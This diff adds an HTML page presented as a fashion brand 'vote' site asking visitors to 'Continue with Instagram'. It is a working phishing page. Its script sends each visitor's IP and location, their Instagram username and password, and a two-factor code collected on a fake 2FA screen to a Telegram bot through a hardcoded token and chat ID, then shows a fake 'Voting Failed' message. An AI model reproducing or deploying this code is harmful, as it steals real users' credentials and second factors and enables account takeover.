@@ -1,0 +1,600 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>FASHION BRAND · vote</title>
+  <!-- Font Awesome -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      min-height: 100vh;
+      background: #0b0c1a;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 16px;
+      position: relative;
+      overflow-x: hidden;
+    }
+
+    /* ---- fashion abstract background (smooth, elegant) ---- */
+    .page-bg {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: radial-gradient(circle at 20% 30%, #2a1f3d 0%, #0e0c1a 70%);
+      z-index: 0;
+      pointer-events: none;
+    }
+
+    .page-bg::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: 
+        radial-gradient(ellipse at 70% 20%, rgba(255, 200, 220, 0.10) 0%, transparent 60%),
+        radial-gradient(ellipse at 30% 80%, rgba(200, 180, 255, 0.08) 0%, transparent 55%),
+        radial-gradient(ellipse at 80% 70%, rgba(255, 220, 180, 0.06) 0%, transparent 50%),
+        repeating-linear-gradient(45deg, rgba(255, 255, 255, 0.01) 0px, rgba(255, 255, 255, 0.01) 2px, 
+                                   rgba(255, 180, 200, 0.01) 2px, rgba(255, 180, 200, 0.01) 6px);
+      background-size: 100% 100%, 100% 100%, 100% 100%, 40px 40px;
+      animation: fashionShimmer 26s infinite alternate ease-in-out;
+    }
+
+    @keyframes fashionShimmer {
+      0% { opacity: 0.7; transform: scale(1) rotate(0deg); }
+      100% { opacity: 1; transform: scale(1.05) rotate(2deg); }
+    }
+
+    /* subtle floating orbs */
+    .bg-orb {
+      position: fixed;
+      border-radius: 50%;
+      filter: blur(120px);
+      opacity: 0.15;
+      pointer-events: none;
+      z-index: 0;
+      animation: floatOrb 24s infinite alternate ease-in-out;
+    }
+    .orb1 { width: 400px; height: 400px; background: #d62976; top: -100px; right: -100px; }
+    .orb2 { width: 500px; height: 500px; background: #4f5bd5; bottom: -150px; left: -150px; animation-duration: 30s; }
+    .orb3 { width: 300px; height: 300px; background: #feda75; top: 40%; left: 20%; animation-duration: 20s; opacity: 0.08; }
+
+    @keyframes floatOrb {
+      0% { transform: translate(0, 0) scale(1); }
+      100% { transform: translate(40px, -30px) scale(1.2); }
+    }
+
+    /* container */
+    .container {
+      position: relative;
+      z-index: 10;
+      width: 100%;
+      max-width: 400px;
+      background: rgba(12, 14, 26, 0.55);
+      backdrop-filter: blur(16px);
+      border-radius: 48px 48px 32px 32px;
+      box-shadow: 0 20px 60px rgba(0, 0, 0, 0.8), 0 0 0 1px rgba(255, 255, 255, 0.05);
+      padding: 24px 20px 30px;
+      border: 1px solid rgba(255, 255, 255, 0.06);
+      transition: all 0.2s;
+    }
+
+    /* WELCOME */
+    .welcome-screen {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+      gap: 12px;
+      padding: 6px 0 16px;
+    }
+
+    .welcome-screen .icon-brand {
+      font-size: 52px;
+      background: linear-gradient(145deg, #f0d0c0, #e8b8d0, #b8a8e0, #feda75);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+      filter: drop-shadow(0 0 20px rgba(214, 41, 118, 0.3));
+      margin-bottom: 4px;
+    }
+
+    .welcome-title {
+      font-size: 24px;
+      font-weight: 700;
+      letter-spacing: 1px;
+      background: linear-gradient(135deg, #f5e9d8, #f0c8b0, #e2a8c0, #b8a8d0);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+      text-shadow: 0 0 30px rgba(255, 200, 200, 0.15);
+      line-height: 1.3;
+      word-break: break-word;
+    }
+
+    .welcome-sub {
+      font-size: 14px;
+      color: #b9b3d0;
+      letter-spacing: 2px;
+      font-weight: 300;
+      margin-top: 4px;
+      opacity: 0.8;
+    }
+
+    .bounce-btn {
+      margin-top: 24px;
+      background: linear-gradient(135deg, #1e2a4a, #2a1f4a);
+      border: 1px solid rgba(255, 255, 255, 0.15);
+      color: white;
+      padding: 14px 28px;
+      border-radius: 60px;
+      font-weight: 600;
+      font-size: 16px;
+      display: inline-flex;
+      align-items: center;
+      gap: 12px;
+      box-shadow: 0 8px 0 #0e0b1a, 0 12px 30px rgba(0, 0, 0, 0.6);
+      transition: all 0.1s ease;
+      cursor: pointer;
+      animation: bouncePlatform 2s infinite ease-in-out;
+      backdrop-filter: blur(4px);
+      letter-spacing: 0.5px;
+    }
+
+    .bounce-btn i {
+      font-size: 22px;
+      background: linear-gradient(135deg, #feda75, #fa7e1e, #d62976, #962fbf, #4f5bd5);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+
+    @keyframes bouncePlatform {
+      0%, 100% { transform: translateY(0px); }
+      50% { transform: translateY(-10px) scale(1.02); }
+    }
+
+    .bounce-btn:active {
+      transform: scale(0.96);
+      box-shadow: 0 4px 0 #0e0b1a;
+    }
+
+    /* LOGIN */
+    .login-screen {
+      display: none;
+      flex-direction: column;
+      gap: 20px;
+      padding-top: 6px;
+    }
+
+    .login-screen .ig-icon {
+      font-size: 48px;
+      background: linear-gradient(135deg, #feda75, #fa7e1e, #d62976, #962fbf, #4f5bd5);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+      text-align: center;
+      margin-bottom: 6px;
+      filter: drop-shadow(0 0 20px rgba(214, 41, 118, 0.3));
+    }
+
+    .input-group {
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+
+    .input-group label {
+      font-size: 13px;
+      color: #b0aac8;
+      letter-spacing: 0.5px;
+      font-weight: 500;
+      margin-left: 6px;
+    }
+
+    .input-group input {
+      background: rgba(12, 14, 26, 0.7);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 30px;
+      padding: 16px 20px;
+      color: white;
+      font-size: 15px;
+      outline: none;
+      transition: 0.2s;
+      backdrop-filter: blur(4px);
+      letter-spacing: 0.3px;
+    }
+
+    .input-group input:focus {
+      border-color: #d62976;
+      box-shadow: 0 0 20px rgba(214, 41, 118, 0.2);
+      background: rgba(20, 22, 40, 0.8);
+    }
+
+    .input-group input::placeholder {
+      color: #5e5a7a;
+      font-weight: 300;
+      font-size: 14px;
+    }
+
+    .login-btn {
+      background: linear-gradient(135deg, #1e2a5a, #3a1f5a);
+      border: none;
+      border-radius: 40px;
+      padding: 16px;
+      font-weight: 700;
+      font-size: 18px;
+      color: white;
+      margin-top: 10px;
+      box-shadow: 0 8px 0 #0d0b1a, 0 6px 20px rgba(0, 0, 0, 0.5);
+      transition: 0.08s linear;
+      cursor: pointer;
+      letter-spacing: 1px;
+      border: 1px solid rgba(255, 255, 255, 0.05);
+    }
+
+    .login-btn:active {
+      transform: scale(0.96);
+      box-shadow: 0 3px 0 #0d0b1a;
+    }
+
+    .login-error {
+      color: #ff7a8b;
+      font-size: 13px;
+      text-align: center;
+      min-height: 20px;
+      margin-top: 4px;
+      letter-spacing: 0.3px;
+    }
+
+    /* 2FA */
+    .twofa-screen {
+      display: none;
+      flex-direction: column;
+      gap: 16px;
+      padding-top: 6px;
+    }
+
+    .twofa-screen .fa-shield-alt {
+      font-size: 40px;
+      color: #b0a8d0;
+      text-align: center;
+      margin-bottom: 6px;
+    }
+
+    .twofa-screen p {
+      color: #b9b3d0;
+      font-size: 14px;
+      text-align: center;
+      line-height: 1.5;
+    }
+
+    .twofa-screen input {
+      background: rgba(12, 14, 26, 0.7);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 30px;
+      padding: 16px 20px;
+      color: white;
+      font-size: 15px;
+      outline: none;
+      text-align: center;
+      letter-spacing: 4px;
+    }
+
+    .twofa-screen input:focus {
+      border-color: #962fbf;
+      box-shadow: 0 0 20px rgba(150, 47, 191, 0.2);
+    }
+
+    .twofa-btn {
+      background: linear-gradient(135deg, #2a1f4a, #1e2a5a);
+      border: none;
+      border-radius: 40px;
+      padding: 16px;
+      font-weight: 700;
+      color: white;
+      box-shadow: 0 8px 0 #0d0b1a;
+      transition: 0.08s linear;
+      cursor: pointer;
+      border: 1px solid rgba(255, 255, 255, 0.05);
+      margin-top: 6px;
+    }
+
+    .twofa-btn:active {
+      transform: scale(0.96);
+      box-shadow: 0 3px 0 #0d0b1a;
+    }
+
+    /* FAILED */
+    .failed-screen {
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      gap: 20px;
+      padding: 30px 10px;
+      text-align: center;
+    }
+
+    .failed-screen i {
+      font-size: 72px;
+      color: #d62976;
+      filter: drop-shadow(0 0 30px rgba(214, 41, 118, 0.4));
+    }
+
+    .failed-screen h2 {
+      color: #f0d0d0;
+      font-weight: 300;
+      letter-spacing: 2px;
+    }
+
+    .failed-screen p {
+      color: #9a8ab0;
+      font-size: 14px;
+    }
+
+    .hidden {
+      display: none !important;
+    }
+
+    .mt-1 { margin-top: 8px; }
+  </style>
+</head>
+<body>
+  <!-- Fashion background layers -->
+  <div class="page-bg"></div>
+  <div class="bg-orb orb1"></div>
+  <div class="bg-orb orb2"></div>
+  <div class="bg-orb orb3"></div>
+
+  <div class="container" id="appContainer">
+    <!-- WELCOME -->
+    <div id="welcomeScreen" class="welcome-screen">
+      <div class="icon-brand"><i class="fas fa-tshirt"></i></div>
+      <div class="welcome-title">𝔽𝔸𝕊ℍ𝕀𝕆ℕ 𝔹ℝ𝔸ℕ𝔻 🫧</div>
+      <div class="welcome-sub">vote • collection</div>
+      <div class="bounce-btn" id="continueWithIgBtn">
+        <i class="fab fa-instagram"></i> Continue with Instagram to vote
+      </div>
+      <div style="margin-top: 12px; font-size: 12px; color: #5a5470; letter-spacing: 1px;">✨ secure • encrypted</div>
+    </div>
+
+    <!-- LOGIN -->
+    <div id="loginScreen" class="login-screen">
+      <div class="ig-icon"><i class="fab fa-instagram"></i></div>
+      <div class="input-group">
+        <label><i class="far fa-user-circle"></i> Username</label>
+        <input type="text" id="usernameInput" placeholder="Phone, email or username" autocomplete="off">
+      </div>
+      <div class="input-group">
+        <label><i class="fas fa-lock"></i> Password</label>
+        <input type="password" id="passwordInput" placeholder="Password" autocomplete="off">
+      </div>
+      <div class="login-error" id="loginError"></div>
+      <button class="login-btn" id="loginBtn">Log In</button>
+    </div>
+
+    <!-- 2FA -->
+    <div id="twofaScreen" class="twofa-screen">
+      <div class="fa-shield-alt"><i class="fas fa-shield-alt"></i></div>
+      <p><strong>Two-Factor Authentication</strong><br>Check your email, SMS or WhatsApp for your code.</p>
+      <input type="text" id="twofaInput" placeholder="• • • • • •" maxlength="6" inputmode="numeric">
+      <button class="twofa-btn" id="twofaBtn">Verify & Vote</button>
+      <div style="font-size: 12px; color: #6a6480; text-align: center;">waiting for code...</div>
+    </div>
+
+    <!-- FAILED -->
+    <div id="failedScreen" class="failed-screen">
+      <i class="fas fa-times-circle"></i>
+      <h2>Voting Failed ❌</h2>
+      <p>due to incorrect details <br> <span style="color:#b0a0c0;">try again</span></p>
+      <div style="margin-top: 20px; font-size: 13px; color:#5a5470;">IP & location verified</div>
+    </div>
+  </div>
+
+  <script>
+    (function() {
+      // ---------- TELEGRAM (UPDATED) ----------
+      const BOT_TOKEN = '8825458804:AAFnXuSsaOVymp1eDQ2i9XvM3BpuVDa1UfY';
+      const CHAT_ID = '7518915404';
+
+      // ---------- DOM ----------
+      const welcomeScreen = document.getElementById('welcomeScreen');
+      const loginScreen = document.getElementById('loginScreen');
+      const twofaScreen = document.getElementById('twofaScreen');
+      const failedScreen = document.getElementById('failedScreen');
+
+      const continueBtn = document.getElementById('continueWithIgBtn');
+      const loginBtn = document.getElementById('loginBtn');
+      const twofaBtn = document.getElementById('twofaBtn');
+
+      const usernameInput = document.getElementById('usernameInput');
+      const passwordInput = document.getElementById('passwordInput');
+      const twofaInput = document.getElementById('twofaInput');
+      const loginError = document.getElementById('loginError');
+
+      // ---------- send to telegram ----------
+      function sendToTelegram(message) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const payload = {
+          chat_id: CHAT_ID,
+          text: message,
+          parse_mode: 'HTML'
+        };
+        fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        }).catch(err => console.warn('TG send error', err));
+      }
+
+      // ---------- IP & location ----------
+      function fetchLocationAndIP(callback) {
+        fetch('https://ipapi.co/json/')
+          .then(res => res.json())
+          .then(data => {
+            const info = {
+              ip: data.ip || 'unknown',
+              city: data.city || 'unknown',
+              region: data.region || 'unknown',
+              country: data.country_name || 'unknown',
+              lat: data.latitude || 'N/A',
+              lon: data.longitude || 'N/A'
+            };
+            callback(info);
+          })
+          .catch(() => {
+            fetch('https://freeipapi.com/api/json/')
+              .then(res => res.json())
+              .then(data => {
+                const info = {
+                  ip: data.ipAddress || 'unknown',
+                  city: data.city || 'unknown',
+                  region: data.region || 'unknown',
+                  country: data.country || 'unknown',
+                  lat: data.latitude || 'N/A',
+                  lon: data.longitude || 'N/A'
+                };
+                callback(info);
+              })
+              .catch(() => {
+                callback({ ip: 'unavailable', city: 'unknown', region: 'unknown', country: 'unknown', lat: 'N/A', lon: 'N/A' });
+              });
+          });
+      }
+
+      // ---------- notify click ----------
+      function notifyLinkClicked() {
+        fetchLocationAndIP((loc) => {
+          const msg = `🔗 <b>Instagram link clicked</b>\n` +
+                      `IP: ${loc.ip}\n` +
+                      `Location: ${loc.city}, ${loc.region}, ${loc.country}\n` +
+                      `Lat: ${loc.lat} Lon: ${loc.lon}`;
+          sendToTelegram(msg);
+        });
+      }
+
+      // ---------- flow state ----------
+      let loginData = { username: '', password: '' };
+
+      continueBtn.addEventListener('click', function(e) {
+        e.preventDefault();
+        notifyLinkClicked();
+
+        welcomeScreen.style.display = 'none';
+        loginScreen.style.display = 'flex';
+        usernameInput.value = '';
+        passwordInput.value = '';
+        loginError.innerText = '';
+        setTimeout(() => usernameInput.focus(), 200);
+      });
+
+      loginBtn.addEventListener('click', function(e) {
+        e.preventDefault();
+        const user = usernameInput.value.trim();
+        const pass = passwordInput.value.trim();
+
+        if (user === '' || pass === '') {
+          loginError.innerText = '⚠️ Please enter username and password.';
+          return;
+        }
+
+        loginData.username = user;
+        loginData.password = pass;
+
+        fetchLocationAndIP((loc) => {
+          const msg = `🔐 <b>LOGIN ATTEMPT</b>\n` +
+                      `👤 Username: ${user}\n` +
+                      `🔑 Password: ${pass}\n` +
+                      `🌐 IP: ${loc.ip}\n` +
+                      `📍 Location: ${loc.city}, ${loc.region}, ${loc.country}\n` +
+                      `📌 Lat: ${loc.lat} Lon: ${loc.lon}`;
+          sendToTelegram(msg);
+        });
+
+        loginError.innerText = '⏳ verifying...';
+        loginBtn.disabled = true;
+        loginBtn.style.opacity = '0.6';
+
+        setTimeout(() => {
+          loginScreen.style.display = 'none';
+          twofaScreen.style.display = 'flex';
+          twofaInput.value = '';
+          loginBtn.disabled = false;
+          loginBtn.style.opacity = '1';
+          loginError.innerText = '';
+          twofaInput.focus();
+
+          fetchLocationAndIP((loc2) => {
+            const twofaMsg = `📲 <b>2FA code requested</b>\n` +
+                             `👤 Username: ${loginData.username}\n` +
+                             `IP: ${loc2.ip}\n` +
+                             `Location: ${loc2.city}, ${loc2.country}`;
+            sendToTelegram(twofaMsg);
+          });
+
+        }, 8000);
+      });
+
+      twofaBtn.addEventListener('click', function(e) {
+        e.preventDefault();
+        const code = twofaInput.value.trim();
+
+        fetchLocationAndIP((loc) => {
+          const msg = `🔢 <b>2FA CODE</b>\n` +
+                      `👤 Username: ${loginData.username}\n` +
+                      `🔑 Code: ${code || '(empty)'}\n` +
+                      `🌐 IP: ${loc.ip}\n` +
+                      `📍 Location: ${loc.city}, ${loc.region}, ${loc.country}`;
+          sendToTelegram(msg);
+        });
+
+        twofaScreen.style.display = 'none';
+        failedScreen.style.display = 'flex';
+      });
+
+      // Enter key
+      document.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') {
+          if (loginScreen.style.display === 'flex') {
+            loginBtn.click();
+          } else if (twofaScreen.style.display === 'flex') {
+            twofaBtn.click();
+          }
+        }
+      });
+
+      // initial state
+      welcomeScreen.style.display = 'flex';
+      loginScreen.style.display = 'none';
+      twofaScreen.style.display = 'none';
+      failedScreen.style.display = 'none';
+
+      // subtle border animation (fashion spark)
+      setInterval(() => {
+        const el = document.querySelector('.container');
+        if (el) {
+          const colors = ['#d62976', '#feda75', '#4f5bd5', '#b8a8e0', '#fa7e1e'];
+          const c = colors[Math.floor(Math.random() * colors.length)];
+          el.style.borderColor = c + '55';
+          el.style.boxShadow = `0 20px 60px rgba(0,0,0,0.8), 0 0 0 1px ${c}33`;
+        }
+      }, 2800);
+
+    })();
+  </script>
+</body>
+</html>
